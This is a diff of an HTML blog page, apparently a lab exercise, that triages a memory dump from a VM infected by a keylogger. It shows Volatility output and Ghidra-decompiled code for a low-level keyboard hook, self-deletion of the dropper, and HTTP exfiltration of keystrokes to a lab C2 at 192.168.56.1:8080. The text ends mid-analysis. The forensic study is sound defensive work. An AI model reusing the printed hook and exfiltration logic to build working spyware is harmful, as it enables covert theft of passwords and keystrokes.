@@ -67,8 +67,9 @@
           <a href="https://github.com/DeceptiveRat/Study_Blog/blob/main/Memory%20Forensics/Post%201%20-%20downloader%20and%20keylogger.md" target="_blank" rel="noopener noreferrer" class="action-btn primary detail-link-btn original-link">Original on GitHub ↗</a>
           <span class="post-note">Written in English</span>
         </div>
+        <nav class="toc" aria-label="Contents"><p class="toc-title">Contents</p><ol><li class="toc-h2"><a class="toc-link" href="#1-scenario">1. Scenario</a></li><li class="toc-h2"><a class="toc-link" href="#2-analyzing-memory-dump">2. analyzing memory dump</a></li><li class="toc-h3"><a class="toc-link" href="#21-viewing-active-processes">2.1. viewing active processes</a></li><li class="toc-h3"><a class="toc-link" href="#22-viewing-process-tree">2.2. viewing process tree</a></li><li class="toc-h3"><a class="toc-link" href="#23-disassembling-pid-5740">2.3. disassembling PID 5740</a></li><li class="toc-h3"><a class="toc-link" href="#24-open-connections">2.4. open connections</a></li><li class="toc-h3"><a class="toc-link" href="#25-threads">2.5. threads</a></li><li class="toc-h3"><a class="toc-link" href="#26-process-history">2.6. process history</a></li><li class="toc-h3"><a class="toc-link" href="#27-memory">2.7. memory</a></li><li class="toc-h2"><a class="toc-link" href="#3-conclusion">3. conclusion</a></li><li class="toc-h2"><a class="toc-link" href="#references">references</a></li></ol></nav>
         <div class="prose" lang="en">
-<h2>1. Scenario</h2>
+<h2 id="1-scenario">1. Scenario</h2>
 <p>User executed an exe file they found on the Internet.</p>
 <p>The exe file, named <em>malware_downloader.exe</em>, works as follows:</p>
 <ol>
@@ -93,15 +94,15 @@
 [REMOVED]
 $ VBoxManage debugvm {ID} dumpvmcore --filename keylogger_captured.raw
 </code></pre>
-<h2>2. analyzing memory dump</h2>
-<h3>2.1. viewing active processes</h3>
+<h2 id="2-analyzing-memory-dump">2. analyzing memory dump</h2>
+<h3 id="21-viewing-active-processes">2.1. viewing active processes</h3>
 <p>First, I checked pslist:</p>
 <pre><code class="language-sh">$ vol -r pretty -f keylogger_captured.raw windows.pslist &gt; pslist.txt
 $ cat pslist.txt
 [REMOVED]
 </code></pre>
 <p>Upon first glance, nothing looked suspicious.</p>
-<h3>2.2. viewing process tree</h3>
+<h3 id="22-viewing-process-tree">2.2. viewing process tree</h3>
 <p>Next I checked the process tree:</p>
 <pre><code class="language-sh">$ vol -f keylogger_captured.raw -r pretty windows.pstree &gt; pstree.txt
 $ cat pstree.txt
@@ -119,7 +120,7 @@ Volatility 3 Framework 2.27.0
 ** | 4712 | 5740 |    conhost.exe | 0xac87abc650c0 |       4 |       - |         1 | False | 2026-04-08 06:06:16.000000 UTC |      N/A |      \Device\HarddiskVolume2\Windows\System32\conhost.exe |                                                 \??\C:\Windows\system32\conhost.exe 0x4 |      C:\Windows\system32\conhost.exe
 </code></pre>
 <p>Upon further analysis, there are 2 things that catch my eye. First, the command line argument shows a suspicious exe file in the download directory. Next, the image is under <code>C:\Users\Public</code> which is strange for <em>Windows Defender</em>.</p>
-<h3>2.3. disassembling PID 5740</h3>
+<h3 id="23-disassembling-pid-5740">2.3. disassembling PID 5740</h3>
 <pre><code class="language-sh">$ vol -f keylogger_captured.raw windows.pslist --dump --pid 5740
 Volatility 3 Framework 2.27.0
 Progress:  100.00               PDB scanning finished
@@ -128,31 +129,31 @@ PID     PPID    ImageFileName   Offset(V)       Threads Handles SessionId       
 $ file 5740.Windows\ Defend.0x7ff7b1310000.dmp
 5740.Windows Defend.0x7ff7b1310000.dmp: PE32+ executable (console) x86-64, for MS Windows, 19 sections
 </code></pre>
-<p><img src="keylogger-memory-triage/imported_functions_1.png" alt="imported_functions_1" /><br />
-<img src="keylogger-memory-triage/imported_functions_2.png" alt="imported_functions_2" /></p>
+<p><img src="keylogger-memory-triage/imported_functions_1.webp" alt="imported_functions_1" width="246" height="235" loading="lazy" decoding="async" /><br />
+<img src="keylogger-memory-triage/imported_functions_2.webp" alt="imported_functions_2" width="228" height="260" loading="lazy" decoding="async" /></p>
 <p>Upon dumping and the executable and viewing imported functions, several interesting functions can be seen. The executable seems to 1) create threads, 2) create hooks, and 3) connect to a remote server.</p>
 <p>First, let's check references to WININET functions:</p>
-<pre><code class="language-C">undefined8 FUN_7ff7b1311761(void)
-{
-[REMOVED]
-  local_20 = InternetOpenA(&quot;keylogger&quot;,1,0,0,in_stack_fffffffffffffd08 &amp; 0xffffffff00000000);
-[REMOVED]
-    local_28 = InternetConnectA(local_20,&quot;192.168.56.1&quot;,0x1f90,0,0,CONCAT44(uVar5,3),0,0);
-[REMOVED]
-      local_30 = HttpOpenRequestA(local_28,&amp;DAT_7ff7b131a02b,&quot;/logs/&quot;,0,0,0,0,0);
-[REMOVED]
-        FUN_7ff7b1317fb0(local_2a8,(uint **)&quot;{\&quot;content\&quot;: \&quot;STARTOFKEYS_%s_ENDOFKEYS\&quot;}&quot;,
-                         (uint *)s_NOTEPAD[13][160][160][160][160][_7ff7b131d040,uVar2);
-						builtin_strncpy(local_2d8,&quot;Content-Type: application/json\r\n&quot;,0x21);
-[REMOVED]
-						iVar1 = HttpSendRequestA(local_30,local_2d8,sVar4 &amp; 0xffffffff,local_2a8,sVar3 &amp; 0xffffffff)
-[REMOVED]
+<pre><code class="language-C"><span class="tok-n">undefined8</span><span class="tok-w"> </span><span class="tok-nf">FUN_7ff7b1311761</span><span class="tok-p">(</span><span class="tok-kt">void</span><span class="tok-p">)</span>
+<span class="tok-p">{</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
+<span class="tok-w">  </span><span class="tok-n">local_20</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-n">InternetOpenA</span><span class="tok-p">(</span><span class="tok-s">"keylogger"</span><span class="tok-p">,</span><span class="tok-mi">1</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-n">in_stack_fffffffffffffd08</span><span class="tok-w"> </span><span class="tok-o">&amp;</span><span class="tok-w"> </span><span class="tok-mh">0xffffffff00000000</span><span class="tok-p">);</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
+<span class="tok-w">    </span><span class="tok-n">local_28</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-n">InternetConnectA</span><span class="tok-p">(</span><span class="tok-n">local_20</span><span class="tok-p">,</span><span class="tok-s">"192.168.56.1"</span><span class="tok-p">,</span><span class="tok-mh">0x1f90</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-n">CONCAT44</span><span class="tok-p">(</span><span class="tok-n">uVar5</span><span class="tok-p">,</span><span class="tok-mi">3</span><span class="tok-p">),</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">);</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
+<span class="tok-w">      </span><span class="tok-n">local_30</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-n">HttpOpenRequestA</span><span class="tok-p">(</span><span class="tok-n">local_28</span><span class="tok-p">,</span><span class="tok-o">&amp;</span><span class="tok-n">DAT_7ff7b131a02b</span><span class="tok-p">,</span><span class="tok-s">"/logs/"</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">);</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
+<span class="tok-w">        </span><span class="tok-n">FUN_7ff7b1317fb0</span><span class="tok-p">(</span><span class="tok-n">local_2a8</span><span class="tok-p">,(</span><span class="tok-n">uint</span><span class="tok-w"> </span><span class="tok-o">**</span><span class="tok-p">)</span><span class="tok-s">"{</span><span class="tok-se">\"</span><span class="tok-s">content</span><span class="tok-se">\"</span><span class="tok-s">: </span><span class="tok-se">\"</span><span class="tok-s">STARTOFKEYS_%s_ENDOFKEYS</span><span class="tok-se">\"</span><span class="tok-s">}"</span><span class="tok-p">,</span>
+<span class="tok-w">                         </span><span class="tok-p">(</span><span class="tok-n">uint</span><span class="tok-w"> </span><span class="tok-o">*</span><span class="tok-p">)</span><span class="tok-n">s_NOTEPAD</span><span class="tok-p">[</span><span class="tok-mi">13</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-n">_7ff7b131d040</span><span class="tok-p">,</span><span class="tok-n">uVar2</span><span class="tok-p">);</span>
+<span class="tok-w">						</span><span class="tok-n">builtin_strncpy</span><span class="tok-p">(</span><span class="tok-n">local_2d8</span><span class="tok-p">,</span><span class="tok-s">"Content-Type: application/json</span><span class="tok-se">\r\n</span><span class="tok-s">"</span><span class="tok-p">,</span><span class="tok-mh">0x21</span><span class="tok-p">);</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
+<span class="tok-w">						</span><span class="tok-n">iVar1</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-n">HttpSendRequestA</span><span class="tok-p">(</span><span class="tok-n">local_30</span><span class="tok-p">,</span><span class="tok-n">local_2d8</span><span class="tok-p">,</span><span class="tok-n">sVar4</span><span class="tok-w"> </span><span class="tok-o">&amp;</span><span class="tok-w"> </span><span class="tok-mh">0xffffffff</span><span class="tok-p">,</span><span class="tok-n">local_2a8</span><span class="tok-p">,</span><span class="tok-n">sVar3</span><span class="tok-w"> </span><span class="tok-o">&amp;</span><span class="tok-w"> </span><span class="tok-mh">0xffffffff</span><span class="tok-p">)</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
 </code></pre>
 <p>Function at VA <code>0x7ff7b1311761</code> is the only function to reference <code>WININET</code> functions. It seems to establish a connection with the C2 server and send data an HTTP request.</p>
 <p>The C2 server is at IP 192.168.56.1 and port 8080(<code>0x1f90</code>)</p>
 <p>The HTTP request has <code>local_2d8</code> as the request header and <code>local_2a8</code> as the optional data. You can see the content of <code>local_2d8</code> from the <code>strncpy</code> function. <code>local_2a8</code> however, is not as straightforward. It is unclear what <code>FUN_7ff7b1317fb0</code> does, but from the format, it seems to be a function similar to <code>sprintf</code>, where the first argument is the buffer and the of the string follows.</p>
 <p>Assuming this hypothesis is correct, let's view what's inside <code>local_2a8</code>.</p>
-<p><img src="keylogger-memory-triage/5740_VA_7ff7b131d040.png" alt="5740_VA_7ff7b131d040" /></p>
+<p><img src="keylogger-memory-triage/5740_VA_7ff7b131d040.webp" alt="5740_VA_7ff7b131d040" width="446" height="171" loading="lazy" decoding="async" /></p>
 <pre><code class="language-hex">4e 4f 54 45 50 41 44 5b 31 33 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 5b 31 36 30 5d 50 41 53 53 57 4f 52 44 5b 31 36 30 5d 5b 31 38 36 5d 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00 00
 </code></pre>
 <p>This is the data at VA <code>0x7ff7b131d040</code>. We can decode this using <em>Cyberchef</em>.</p>
@@ -162,33 +163,33 @@ $ file 5740.Windows\ Defend.0x7ff7b1310000.dmp
 <pre><code class="language-text">{&quot;content&quot;: &quot;STARTOFKEYS_NOTEPAD[13][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160][160]PASSWORD[160][186]_ENDOFKEYS&quot;}
 </code></pre>
 <p>Now that we know what data is sent to the C2 server, time to see how it is collected. The data in <code>local_2a8</code> suggests keyboard input is being captured and exfiltrated. If this is true, <code>SetWindowsHookExA</code> should create a hook for keyboard input.</p>
-<p><img src="keylogger-memory-triage/5740_SetWindowsHookExA_references.png" alt="5740_SetWindowsHookExA_references" /></p>
+<p><img src="keylogger-memory-triage/5740_SetWindowsHookExA_references.webp" alt="5740_SetWindowsHookExA_references" width="667" height="93" loading="lazy" decoding="async" /></p>
 <p>There is only 1 reference to <code>SetWindowsHookExA</code>, at <code>0x7ff7b131168b</code>. Following this address, we can see:</p>
-<pre><code class="language-C">undefined8 FUN_7ff7b131161a(undefined8 param_1,longlong param_2)
-[REMOVED]
-  Sleep(1000);
-  remove(*(char **)(param_2 + 8));
-  memset(s_NOTEPAD[13][160][160][160][160][_7ff7b131d040,0,500);
-  local_10 = SetWindowsHookExA(0xd,(HOOKPROC)&amp;LAB_7ff7b1311480,(HINSTANCE)0x0,0);
-  if (local_10 == (HHOOK)0x0) {
-    uVar1 = 0xffffffff;
-  }
-  else {
-    InitializeCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
-    CreateThread((LPSECURITY_ATTRIBUTES)0x0,0,(LPTHREAD_START_ROUTINE)&amp;LAB_7ff7b13115a1,(LPVOID)0x0,
-                 0,(LPDWORD)0x0);
-    while( true ) {
-      local_14 = GetMessageW(&amp;local_48,(HWND)0x0,0,0);
-      if (local_14 == 0) break;
-      TranslateMessage(&amp;local_48);
-      DispatchMessageW(&amp;local_48);
-    }
-    DeleteCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
-    UnhookWindowsHookEx(local_10);
-    uVar1 = 0;
-  }
-  return uVar1;
-}
+<pre><code class="language-C"><span class="tok-n">undefined8</span><span class="tok-w"> </span><span class="tok-nf">FUN_7ff7b131161a</span><span class="tok-p">(</span><span class="tok-n">undefined8</span><span class="tok-w"> </span><span class="tok-n">param_1</span><span class="tok-p">,</span><span class="tok-n">longlong</span><span class="tok-w"> </span><span class="tok-n">param_2</span><span class="tok-p">)</span>
+<span class="tok-p">[</span><span class="tok-n">REMOVED</span><span class="tok-p">]</span>
+<span class="tok-w">  </span><span class="tok-n">Sleep</span><span class="tok-p">(</span><span class="tok-mi">1000</span><span class="tok-p">);</span>
+<span class="tok-w">  </span><span class="tok-n">remove</span><span class="tok-p">(</span><span class="tok-o">*</span><span class="tok-p">(</span><span class="tok-kt">char</span><span class="tok-w"> </span><span class="tok-o">**</span><span class="tok-p">)(</span><span class="tok-n">param_2</span><span class="tok-w"> </span><span class="tok-o">+</span><span class="tok-w"> </span><span class="tok-mi">8</span><span class="tok-p">));</span>
+<span class="tok-w">  </span><span class="tok-n">memset</span><span class="tok-p">(</span><span class="tok-n">s_NOTEPAD</span><span class="tok-p">[</span><span class="tok-mi">13</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-n">_7ff7b131d040</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">500</span><span class="tok-p">);</span>
+<span class="tok-w">  </span><span class="tok-n">local_10</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-n">SetWindowsHookExA</span><span class="tok-p">(</span><span class="tok-mh">0xd</span><span class="tok-p">,(</span><span class="tok-n">HOOKPROC</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">LAB_7ff7b1311480</span><span class="tok-p">,(</span><span class="tok-n">HINSTANCE</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">);</span>
+<span class="tok-w">  </span><span class="tok-k">if</span><span class="tok-w"> </span><span class="tok-p">(</span><span class="tok-n">local_10</span><span class="tok-w"> </span><span class="tok-o">==</span><span class="tok-w"> </span><span class="tok-p">(</span><span class="tok-n">HHOOK</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">)</span><span class="tok-w"> </span><span class="tok-p">{</span>
+<span class="tok-w">    </span><span class="tok-n">uVar1</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-mh">0xffffffff</span><span class="tok-p">;</span>
+<span class="tok-w">  </span><span class="tok-p">}</span>
+<span class="tok-w">  </span><span class="tok-k">else</span><span class="tok-w"> </span><span class="tok-p">{</span>
+<span class="tok-w">    </span><span class="tok-n">InitializeCriticalSection</span><span class="tok-p">((</span><span class="tok-n">LPCRITICAL_SECTION</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">DAT_7ff7b131d240</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-n">CreateThread</span><span class="tok-p">((</span><span class="tok-n">LPSECURITY_ATTRIBUTES</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,(</span><span class="tok-n">LPTHREAD_START_ROUTINE</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">LAB_7ff7b13115a1</span><span class="tok-p">,(</span><span class="tok-n">LPVOID</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">,</span>
+<span class="tok-w">                 </span><span class="tok-mi">0</span><span class="tok-p">,(</span><span class="tok-n">LPDWORD</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-k">while</span><span class="tok-p">(</span><span class="tok-w"> </span><span class="tok-nb">true</span><span class="tok-w"> </span><span class="tok-p">)</span><span class="tok-w"> </span><span class="tok-p">{</span>
+<span class="tok-w">      </span><span class="tok-n">local_14</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-n">GetMessageW</span><span class="tok-p">(</span><span class="tok-o">&amp;</span><span class="tok-n">local_48</span><span class="tok-p">,(</span><span class="tok-n">HWND</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">,</span><span class="tok-mi">0</span><span class="tok-p">);</span>
+<span class="tok-w">      </span><span class="tok-k">if</span><span class="tok-w"> </span><span class="tok-p">(</span><span class="tok-n">local_14</span><span class="tok-w"> </span><span class="tok-o">==</span><span class="tok-w"> </span><span class="tok-mi">0</span><span class="tok-p">)</span><span class="tok-w"> </span><span class="tok-k">break</span><span class="tok-p">;</span>
+<span class="tok-w">      </span><span class="tok-n">TranslateMessage</span><span class="tok-p">(</span><span class="tok-o">&amp;</span><span class="tok-n">local_48</span><span class="tok-p">);</span>
+<span class="tok-w">      </span><span class="tok-n">DispatchMessageW</span><span class="tok-p">(</span><span class="tok-o">&amp;</span><span class="tok-n">local_48</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-p">}</span>
+<span class="tok-w">    </span><span class="tok-n">DeleteCriticalSection</span><span class="tok-p">((</span><span class="tok-n">LPCRITICAL_SECTION</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">DAT_7ff7b131d240</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-n">UnhookWindowsHookEx</span><span class="tok-p">(</span><span class="tok-n">local_10</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-n">uVar1</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-mi">0</span><span class="tok-p">;</span>
+<span class="tok-w">  </span><span class="tok-p">}</span>
+<span class="tok-w">  </span><span class="tok-k">return</span><span class="tok-w"> </span><span class="tok-n">uVar1</span><span class="tok-p">;</span>
+<span class="tok-p">}</span>
 </code></pre>
 <p>There are several interesting things we can find out from this function.</p>
 <p>The <code>remove</code> function imported from <em>msvcrt.dll</em> is used to delete a file<sup>[1]</sup>. This means <code>param_2 + 8</code> is a pointer to the filename being deleted. We know that a suspicious exe file was passed as the second command line argument to PID 5740 when it started execution. Because each pointer is 8 bytes long, <code>param_2 + 8</code> would point to the second element in the <code>char*</code> array. Thus we can conclude this function is the main function, and that <code>C:\Users\User\Downloads\malware_downloader.exe</code> is the parent that spawned PID 5740.</p>
@@ -196,26 +197,26 @@ $ file 5740.Windows\ Defend.0x7ff7b1310000.dmp
 <p>The message functions are there because Windows requires a message loop to process low-level hooks<sup>[4]</sup>.</p>
 <p><code>0xd</code> is 13 in decimal, which means <code>SetWindowsHookExA</code> sets a hook on <code>WH_KEYBOARD_LL</code><sup>[2]</sup>. This confirms our suspicion that keyboard input is being captured.</p>
 <p>At <code>0x7ff7b1311480</code> we should be able to find the hook procedure.</p>
-<pre><code class="language-C">void UndefinedFunction_7ff7b1311480(int param_1,WPARAM param_2,byte *param_3,undefined8 param_4)
-{
-  FILE aFStack_208 [10];
-  byte bStack_9;
+<pre><code class="language-C"><span class="tok-kt">void</span><span class="tok-w"> </span><span class="tok-nf">UndefinedFunction_7ff7b1311480</span><span class="tok-p">(</span><span class="tok-kt">int</span><span class="tok-w"> </span><span class="tok-n">param_1</span><span class="tok-p">,</span><span class="tok-n">WPARAM</span><span class="tok-w"> </span><span class="tok-n">param_2</span><span class="tok-p">,</span><span class="tok-kt">byte</span><span class="tok-w"> </span><span class="tok-o">*</span><span class="tok-n">param_3</span><span class="tok-p">,</span><span class="tok-n">undefined8</span><span class="tok-w"> </span><span class="tok-n">param_4</span><span class="tok-p">)</span>
+<span class="tok-p">{</span>
+<span class="tok-w">  </span><span class="tok-kt">FILE</span><span class="tok-w"> </span><span class="tok-n">aFStack_208</span><span class="tok-w"> </span><span class="tok-p">[</span><span class="tok-mi">10</span><span class="tok-p">];</span>
+<span class="tok-w">  </span><span class="tok-kt">byte</span><span class="tok-w"> </span><span class="tok-n">bStack_9</span><span class="tok-p">;</span>
 
-  if ((param_1 == 0) &amp;&amp; (param_2 == 0x100)) {
-    bStack_9 = *param_3;
-    if (((bStack_9 &lt; 0x41) || (0x5a &lt; bStack_9)) &amp;&amp; ((bStack_9 &lt; 0x30 || (0x39 &lt; bStack_9)))) {
-      FUN_7ff7b1317fb0(aFStack_208,(uint **)&quot;[%ld]&quot;,(uint *)(ulonglong)bStack_9,param_4);
-    }
-    else {
-      FUN_7ff7b1317fb0(aFStack_208,(uint **)&amp;DAT_7ff7b131a006,(uint *)(ulonglong)bStack_9,param_4);
-    }
-    EnterCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
-    strcat(s_NOTEPAD[13][160][160][160][160][_7ff7b131d040,(char *)aFStack_208);
-    LeaveCriticalSection((LPCRITICAL_SECTION)&amp;DAT_7ff7b131d240);
-  }
-  CallNextHookEx((HHOOK)0x0,param_1,param_2,(LPARAM)param_3);
-  return;
-}
+<span class="tok-w">  </span><span class="tok-k">if</span><span class="tok-w"> </span><span class="tok-p">((</span><span class="tok-n">param_1</span><span class="tok-w"> </span><span class="tok-o">==</span><span class="tok-w"> </span><span class="tok-mi">0</span><span class="tok-p">)</span><span class="tok-w"> </span><span class="tok-o">&amp;&amp;</span><span class="tok-w"> </span><span class="tok-p">(</span><span class="tok-n">param_2</span><span class="tok-w"> </span><span class="tok-o">==</span><span class="tok-w"> </span><span class="tok-mh">0x100</span><span class="tok-p">))</span><span class="tok-w"> </span><span class="tok-p">{</span>
+<span class="tok-w">    </span><span class="tok-n">bStack_9</span><span class="tok-w"> </span><span class="tok-o">=</span><span class="tok-w"> </span><span class="tok-o">*</span><span class="tok-n">param_3</span><span class="tok-p">;</span>
+<span class="tok-w">    </span><span class="tok-k">if</span><span class="tok-w"> </span><span class="tok-p">(((</span><span class="tok-n">bStack_9</span><span class="tok-w"> </span><span class="tok-o">&lt;</span><span class="tok-w"> </span><span class="tok-mh">0x41</span><span class="tok-p">)</span><span class="tok-w"> </span><span class="tok-o">||</span><span class="tok-w"> </span><span class="tok-p">(</span><span class="tok-mh">0x5a</span><span class="tok-w"> </span><span class="tok-o">&lt;</span><span class="tok-w"> </span><span class="tok-n">bStack_9</span><span class="tok-p">))</span><span class="tok-w"> </span><span class="tok-o">&amp;&amp;</span><span class="tok-w"> </span><span class="tok-p">((</span><span class="tok-n">bStack_9</span><span class="tok-w"> </span><span class="tok-o">&lt;</span><span class="tok-w"> </span><span class="tok-mh">0x30</span><span class="tok-w"> </span><span class="tok-o">||</span><span class="tok-w"> </span><span class="tok-p">(</span><span class="tok-mh">0x39</span><span class="tok-w"> </span><span class="tok-o">&lt;</span><span class="tok-w"> </span><span class="tok-n">bStack_9</span><span class="tok-p">))))</span><span class="tok-w"> </span><span class="tok-p">{</span>
+<span class="tok-w">      </span><span class="tok-n">FUN_7ff7b1317fb0</span><span class="tok-p">(</span><span class="tok-n">aFStack_208</span><span class="tok-p">,(</span><span class="tok-n">uint</span><span class="tok-w"> </span><span class="tok-o">**</span><span class="tok-p">)</span><span class="tok-s">"[%ld]"</span><span class="tok-p">,(</span><span class="tok-n">uint</span><span class="tok-w"> </span><span class="tok-o">*</span><span class="tok-p">)(</span><span class="tok-n">ulonglong</span><span class="tok-p">)</span><span class="tok-n">bStack_9</span><span class="tok-p">,</span><span class="tok-n">param_4</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-p">}</span>
+<span class="tok-w">    </span><span class="tok-k">else</span><span class="tok-w"> </span><span class="tok-p">{</span>
+<span class="tok-w">      </span><span class="tok-n">FUN_7ff7b1317fb0</span><span class="tok-p">(</span><span class="tok-n">aFStack_208</span><span class="tok-p">,(</span><span class="tok-n">uint</span><span class="tok-w"> </span><span class="tok-o">**</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">DAT_7ff7b131a006</span><span class="tok-p">,(</span><span class="tok-n">uint</span><span class="tok-w"> </span><span class="tok-o">*</span><span class="tok-p">)(</span><span class="tok-n">ulonglong</span><span class="tok-p">)</span><span class="tok-n">bStack_9</span><span class="tok-p">,</span><span class="tok-n">param_4</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-p">}</span>
+<span class="tok-w">    </span><span class="tok-n">EnterCriticalSection</span><span class="tok-p">((</span><span class="tok-n">LPCRITICAL_SECTION</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">DAT_7ff7b131d240</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-n">strcat</span><span class="tok-p">(</span><span class="tok-n">s_NOTEPAD</span><span class="tok-p">[</span><span class="tok-mi">13</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-mi">160</span><span class="tok-p">][</span><span class="tok-n">_7ff7b131d040</span><span class="tok-p">,(</span><span class="tok-kt">char</span><span class="tok-w"> </span><span class="tok-o">*</span><span class="tok-p">)</span><span class="tok-n">aFStack_208</span><span class="tok-p">);</span>
+<span class="tok-w">    </span><span class="tok-n">LeaveCriticalSection</span><span class="tok-p">((</span><span class="tok-n">LPCRITICAL_SECTION</span><span class="tok-p">)</span><span class="tok-o">&amp;</span><span class="tok-n">DAT_7ff7b131d240</span><span class="tok-p">);</span>
+<span class="tok-w">  </span><span class="tok-p">}</span>
+<span class="tok-w">  </span><span class="tok-n">CallNextHookEx</span><span class="tok-p">((</span><span class="tok-n">HHOOK</span><span class="tok-p">)</span><span class="tok-mh">0x0</span><span class="tok-p">,</span><span class="tok-n">param_1</span><span class="tok-p">,</span><span class="tok-n">param_2</span><span class="tok-p">,(</span><span class="tok-n">LPARAM</span><span class="tok-p">)</span><span class="tok-n">param_3</span><span class="tok-p">);</span>
+<span class="tok-w">  </span><span class="tok-k">return</span><span class="tok-p">;</span>
+<span class="tok-p">}</span>
 </code></pre>
 <p>Because this function is a hook procedure, we can tell what each argument is<sup>[3]</sup>. <code>param_4</code> seems to be an error created while disassembling.</p>
 <p>We already concluded <code>FUN_7ff7b1317fb0</code> is a function like <code>sprintf</code>. This means <code>aFStack_208</code> contains some integer surrounded by brackets or <code>DAT_7ff7b131a006</code>. A quick check shows <code>DAT_7ff7b131a006</code> contains &quot;%c&quot;. So <code>aFStack_208</code> contains either an integer or a character. From the string at <code>0x7ff7b131d040</code>, we can infer <code>aFStack_208</code> contains an integer if it is not an ascii character or an ascii character. <code>0x41</code>, <code>0x5a</code>, <code>0x30</code>, and <code>0x39</code> correspond to &quot;A&quot;, &quot;Z&quot;, &quot;0&quot;, and &quot;9&quot;, further supporting our theory.</p>
@@ -225,7 +226,7 @@ $ file 5740.Windows\ Defend.0x7ff7b1310000.dmp
 <li>PID 5740 records keyboard input and sends it to a C2 server at 192.168.56.1:8080</li>
 <li><code>C:\Users\User\Downloads\malware_downloader.exe</code> is the parent process and has been deleted by PID 5740</li>
 </ol>
-<h3>2.4. open connections</h3>
+<h3 id="24-open-connections">2.4. open connections</h3>
 <p>We can verify what we found out from disassembling the executable. First let's check open connections:</p>
 <pre><code class="language-sh">$ vol -r csv -f keylogger_captured.raw windows.netscan &gt; netscan.csv
 $ csvtool readable netscan.csv | grep -e &quot;5740&quot; -e &quot;TreeDepth&quot;
@@ -233,7 +234,7 @@ TreeDepth Offset         Proto LocalAddr                 LocalPort ForeignAddr  
 0         0xac87a8f0f010 TCPv4 192.168.56.5              49673     192.168.56.1 8080        ESTABLISHED 5740 Windows Defend 2026-04-08 06:06:27.000000 UTC
 </code></pre>
 <p>This confirms the C2 IP and port.</p>
